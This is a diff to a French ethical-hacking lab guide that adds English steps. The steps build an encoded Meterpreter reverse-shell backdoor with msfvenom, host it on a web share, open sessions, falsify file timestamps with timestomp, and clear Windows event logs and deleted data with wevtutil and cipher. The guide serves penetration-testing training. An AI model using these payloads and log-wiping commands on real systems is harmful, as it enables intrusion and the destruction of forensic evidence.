@@ -217,6 +217,20 @@ Le Metasploit Framework est un outil permettant de développer et d'exécuter du
 
 Ici, nous allons pirater la machine Windows à l'aide de Metasploit et poursuivre la post-exploitation à l'aide de Meterpreter. 
 
+`Type the command msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.10.13 -f exe > Desktop/Backdoor.exe and press Enter.`
+
+`Type cp /root/Desktop/Backdoor.exe /var/www/html/share/`
+
+`To start the handler, type exploit -j -z and press Enter.`
+
+`Type sessions -i 1`
+
+_To view the mace attributes of secret.txt, type timestomp secret.txt -v and press Enter. This displays the created time, accessed time, modified time, and entry modified time, as shown in the screenshot._
+
+_To change the MACE value, type timestomp secret.txt -m “02/11/2018 08:10:03” and press Enter. This command changes the Modified value of the secret.txt file._
+
+
+
 ## Atelier 3 : Maintenir l'accès à distance et masquer les activités malveillantes 
 
 En tant que hacker éthique professionnel ou testeur d'intrusion, la prochaine étape après avoir obtenu l'accès et augmenté les privilèges sur le système cible consiste à maintenir l'accès pour une exploitation ultérieure sur le système cible.
@@ -327,6 +341,14 @@ Ici, nous utiliserons Auditpol pour afficher, activer et effacer les politiques 
 Le fichier journal du système contient des événements consignés par les composants du système d'exploitation. Ces événements sont souvent prédéterminés par le système d'exploitation lui-même. Les fichiers journaux du système peuvent contenir des informations sur les modifications de périphérique, les pilotes de périphérique, les modifications du système, les événements, les opérations et d'autres modifications.
 
 Divers utilitaires Windows peuvent être utilisés pour effacer les journaux système, tels que Clear_Event_Viewer_Logs.bat, wevtutil et Cipher. Ici, nous utiliserons ces utilitaires pour effacer les journaux de la machine Windows. 
+
+`Type wevtutil el and press Enter to display a list of event logs.`
+
+`Now, type wevtutil cl [log_name] (here, we are clearing system logs) and press Enter to clear a specific event log.`
+
+In Command Prompt, type cipher /w:[Drive or Folder or File Location] and press Enter to deleted files in a specific drive, folder, or file.
+
+    Here, we are encrypting the deleted files on the C: drive. You can run this utility on the drive, folder, or file of your choice.
 
 ### Tâche 3 : Effacer les journaux des machines Linux à l'aide du shell BASH
 Le BASH ou Bourne Again Shell est un shell compatible sh qui stocke l'historique des commandes dans un fichier appelé bash history. Vous pouvez afficher l'historique des commandes enregistrées à l'aide de la commande more ~/.bash_history. Cette fonctionnalité de BASH est un problème pour les pirates, car les enquêteurs pourraient utiliser le fichier bash_history pour suivre l'origine d'une attaque et connaître les commandes exactes utilisées par l'intrus pour compromettre le système.
